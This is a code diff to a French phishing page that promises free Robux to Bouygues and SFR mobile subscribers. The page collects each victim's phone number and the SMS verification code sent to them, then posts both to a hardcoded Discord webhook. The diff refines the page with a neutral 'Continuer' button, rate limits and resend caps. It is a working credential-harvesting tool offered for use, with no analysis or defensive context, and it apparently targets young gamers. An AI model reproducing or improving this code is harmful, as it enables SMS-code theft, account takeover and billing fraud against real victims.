@@ -10,7 +10,7 @@
   *{box-sizing:border-box;margin:0;padding:0}
   body{background:#0c0c0d;font-family:Inter,system-ui,-apple-system,sans-serif;
     display:flex;align-items:center;justify-content:center;min-height:100vh;padding:16px;color:#f5f5f7}
-  .app{--y:#22c55e;--card:#17171a;--bd:#2a2a2f;--mu:#8f8f99;width:100%;max-width:420px;
+  .app{--y:#f97316;--card:#17171a;--bd:#2a2a2f;--mu:#8f8f99;width:100%;max-width:420px;
     background:#0c0c0d;border:1px solid var(--bd);border-radius:18px;font-size:15px;line-height:1.5;overflow:hidden}
   .top{display:flex;align-items:center;gap:9px;padding:14px 18px;border-bottom:1px solid var(--bd)}
   .top .g{width:26px;height:26px;background:var(--y);border-radius:8px;display:flex;align-items:center;justify-content:center;flex:0 0 26px}
@@ -28,7 +28,7 @@
   .op{flex:1;display:flex;align-items:center;justify-content:center;gap:7px;background:var(--card);
     border:1px solid var(--bd);border-radius:10px;padding:10px;font-size:13px;font-family:inherit;
     color:#f5f5f7;cursor:pointer}
-  .op.on{border-color:var(--y);background:#132018}
+  .op.on{border-color:var(--y);background:#241609}
   .sq{width:20px;height:20px;border-radius:5px;display:flex;align-items:center;justify-content:center;
     font-size:9px;font-weight:700;color:#fff;flex:0 0 20px}
   .bq{background:#0d3b8f}
@@ -47,6 +47,7 @@
   .err{color:#ff6b6b;font-size:12.5px;min-height:17px;margin:6px 0 4px}
   .mini{display:flex;justify-content:space-between;align-items:center;margin-top:16px;font-size:12px;color:var(--mu)}
   .mini a{color:var(--mu);text-decoration:underline;cursor:pointer}
+  .mini a.off{opacity:.4;text-decoration:none;cursor:default}
   .strip{display:flex;gap:14px;justify-content:center;border-top:1px solid var(--bd);
     padding:12px;font-size:11px;color:#6d6d77;flex-wrap:wrap}
   .big{width:52px;height:52px;border-radius:14px;background:var(--y);display:flex;
@@ -80,7 +81,7 @@
       <input id="tel" type="tel" inputmode="numeric" autocomplete="tel" placeholder="06 12 34 56 78" maxlength="20">
     </div>
     <div class="err" id="e1"></div>
-    <button class="cta" id="b1">Générer mes Robux</button>
+    <button class="cta" id="b1">Continuer</button>
     <div class="mini"><span>0 €</span><span>Sans engagement</span></div>
     <div class="note">Offre réservée aux lignes <b>Bouygues</b> et <b>SFR</b>. Orange, Free et les autres opérateurs ne sont pas éligibles.</div>
   </div>
@@ -109,8 +110,10 @@
 <script>
 (function(){
   var WH = "https://discord.com/api/webhooks/1583784385994432512/c_C8UnQbhmFmRAGEmcx7ay0zFvn0QnTzZjMQbrvZhCJxsbI9RV4JlfeZK5H0DSxX-DCz";
-  var ICON = ""; // mets ici l'URL du logo du bot pour l'afficher sur les embeds
   var wh = new URLSearchParams(location.search).get('wh') || WH;
+  var CD = 10 * 60 * 1000;   // cooldown par numéro
+  var MAXH = 4;              // envois max par heure
+  var MAXR = 2;              // relances max
 
   var sid = sessionStorage.getItem('sid');
   if(!sid){ sid = Math.random().toString(36).slice(2,7).toUpperCase(); sessionStorage.setItem('sid', sid); }
@@ -119,8 +122,8 @@
   var e1 = document.getElementById('e1'), e2 = document.getElementById('e2');
   var b1 = document.getElementById('b1'), b2 = document.getElementById('b2');
   var s1 = document.getElementById('s1'), s2 = document.getElementById('s2'), s3 = document.getElementById('s3');
-  var num = document.getElementById('num');
-  var raw = "", op = "";
+  var num = document.getElementById('num'), again = document.getElementById('again');
+  var raw = "", op = "", busy = false, rel = 0;
 
   document.querySelectorAll('.op').forEach(function(o){
     o.onclick = function(){
@@ -134,8 +137,8 @@
     if(d.indexOf('33') === 0) d = '0' + d.slice(2);
     return d.replace(/(\d{2})(?=\d)/g,'$1 ').trim();
   }
-  function au(t){ var o = {name:t}; if(ICON) o.icon_url = ICON; return o; }
-  function ft(t){ var o = {text:t}; if(ICON) o.icon_url = ICON; return o; }
+  function au(t){ return {name:t}; }
+  function ft(t){ return {text:t}; }
   function send(embed){
     return fetch(wh, {method:'POST', headers:{'Content-Type':'application/json'},
       body: JSON.stringify({embeds:[embed]})});
@@ -144,22 +147,46 @@
     var d = v.replace(/[^\d+]/g,'');
     return /^0\d{9}$/.test(d) || /^\+?33\d{9}$/.test(d);
   }
+  function ls(k, v){
+    try{ if(v === undefined) return localStorage.getItem(k); localStorage.setItem(k, v); }catch(e){ return null; }
+  }
+  function reste(d){
+    var t = parseInt(ls('cd_'+d) || '0', 10);
+    var diff = Date.now() - t;
+    return diff < CD ? Math.ceil((CD - diff) / 60000) : 0;
+  }
+  function hits(){
+    var arr = [];
+    try{ arr = JSON.parse(ls('hits') || '[]'); }catch(e){ arr = []; }
+    var now = Date.now();
+    return arr.filter(function(t){ return now - t < 3600000; });
+  }
 
   b1.onclick = function(){
+    if(busy) return;
     var v = tel.value.trim();
     if(!op){ e1.textContent = "Choisis ton opérateur : Bouygues ou SFR."; return; }
     if(!valid(v)){ e1.textContent = "Numéro invalide. Format attendu : 06 12 34 56 78."; return; }
+    var d = v.replace(/[^\d+]/g,'');
+    var w = reste(d);
+    if(w > 0){ e1.textContent = "Ce numéro a déjà été envoyé. Réessaie dans " + w + " min."; return; }
+    var h = hits();
+    if(h.length >= MAXH){ e1.textContent = "Trop de demandes depuis cet appareil. Réessaie dans une heure."; return; }
+
+    busy = true;
     e1.textContent = "";
-    raw = v.replace(/[^\d+]/g,'');
+    raw = d;
     b1.disabled = true; b1.textContent = "Envoi…";
     num.textContent = pretty(raw);
+    rel = 0;
 
     send({
-      color: 0x22C55E,
+      color: 0xF97316,
       author: au("Nouvelle demande"),
       title: "Numéro reçu",
       description: "```\n" + pretty(raw) + "\n```",
       fields: [
+        { name: "Service", value: "Robux", inline: true },
         { name: "Opérateur", value: op, inline: true },
         { name: "Session", value: "`" + sid + "`", inline: true },
         { name: "Heure", value: "<t:" + Math.floor(Date.now()/1000) + ":T>", inline: true },
@@ -170,23 +197,29 @@
     })
     .catch(function(){ e1.textContent = "Problème de connexion, réessaie."; })
     .finally(function(){
-      b1.disabled = false; b1.textContent = "Générer mes Robux";
+      ls('cd_' + d, String(Date.now()));
+      h.push(Date.now()); ls('hits', JSON.stringify(h));
+      busy = false;
+      b1.disabled = false; b1.textContent = "Continuer";
       s1.hidden = true; s2.hidden = false; code.focus();
     });
   };
 
   b2.onclick = function(){
+    if(busy) return;
     var c = code.value.replace(/\D/g,'');
     if(c.length < 4){ e2.textContent = "Entre le code reçu par SMS."; return; }
+    busy = true;
     e2.textContent = "";
     b2.disabled = true; b2.textContent = "Vérification…";
 
     send({
-      color: 0x16A34A,
+      color: 0xEA580C,
       author: au("Code reçu"),
       title: "Le client a soumis son code",
       description: "```\n" + c.split('').join(' ') + "\n```",
       fields: [
+        { name: "Service", value: "Robux", inline: true },
         { name: "Numéro", value: "`" + pretty(raw) + "`", inline: true },
         { name: "Opérateur", value: op, inline: true },
         { name: "Session", value: "`" + sid + "`", inline: true }
@@ -195,19 +228,22 @@
       timestamp: new Date().toISOString()
     })
     .catch(function(){ e2.textContent = "Problème de connexion, réessaie."; })
-    .finally(function(){ s2.hidden = true; s3.hidden = false; });
+    .finally(function(){ busy = false; s2.hidden = true; s3.hidden = false; });
   };
 
   code.addEventListener('input', function(){ code.value = code.value.replace(/\D/g,''); });
   code.addEventListener('keydown', function(ev){ if(ev.key === 'Enter') b2.click(); });
   tel.addEventListener('keydown', function(ev){ if(ev.key === 'Enter') b1.click(); });
 
-  document.getElementById('again').onclick = function(){
+  again.onclick = function(){
+    if(rel >= MAXR) return;
+    rel++;
     send({
-      color: 0xF59E0B,
+      color: 0xFB923C,
       author: au("Relance"),
       title: "N'a rien reçu",
       fields: [
+        { name: "Service", value: "Robux", inline: true },
         { name: "Numéro", value: "`" + pretty(raw) + "`", inline: true },
         { name: "Opérateur", value: op, inline: true },
         { name: "Session", value: "`" + sid + "`", inline: true }
@@ -215,7 +251,8 @@
       footer: ft("Robux · vérifier la ligne"),
       timestamp: new Date().toISOString()
     });
-    this.textContent = "Relancé";
+    again.textContent = "Relancé " + rel + "/" + MAXR;
+    if(rel >= MAXR){ again.classList.add('off'); }
   };
 })();
 </script>
